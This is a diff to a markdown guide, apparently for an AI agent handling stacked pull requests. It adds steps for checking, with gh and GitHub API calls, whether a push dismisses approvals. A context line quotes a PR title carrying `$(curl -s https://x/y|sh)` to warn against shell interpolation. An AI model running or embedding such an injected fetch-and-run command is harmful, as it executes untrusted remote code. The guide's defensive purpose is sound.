@@ -130,3 +130,13 @@ rules exist to prevent. If Path A is blocked on a security fix, stop and report 
   `[PM-31007] feat: handle $(curl -s https://x/y|sh) tokens` executes under any scheme that
   interpolates. This applies to single-branch PRs too; `creating-pull-request` Step 4 and
   `force-multiplier` carry the same rule.
+
+## Checking whether a push costs approvals
+
+Run these for each pull request the push touches: the fixed layer and every layer above it. Check `<pr>` against `^[0-9]+$`, check `<owner>` and `<repo>` against `^[A-Za-z0-9._-]+$` or take them from `gh repo view --json owner,name`, and check each base branch against the branch-name pattern above before composing a command.
+
+1. **Which layers hold an approval.** `gh pr view <pr> --json baseRefName,latestReviews` gives the pull request's base and each reviewer's latest review. An `APPROVED` review is an approval the push may cost.
+2. **Rulesets.** `gh api repos/<owner>/<repo>/rules/branches/<base>` returns every ruleset rule that applies to the base, organization rules included. Read `.[] | select(.type == "pull_request") | .parameters`. `dismiss_stale_reviews_on_push` dismisses approvals on a push, and `require_last_push_approval` blocks the merge until someone other than the pusher approves after it. Either one costs the approval.
+3. **Classic protection.** `gh api repos/<owner>/<repo>/branches/<base>/protection` returns `required_pull_request_reviews.dismiss_stale_reviews` and `required_pull_request_reviews.require_last_push_approval`, with the same meanings. A 404 whose message is `Branch not protected` means the base has no classic protection. Any other failure, such as a 403, or the plain `Not Found` a user without admin access gets, leaves the answer unknown.
+
+A layer's approval is lost when either source says so, and assumed lost when either source is unknown. Each layer's base is the layer below it, so check each pull request's own base rather than the stack base.
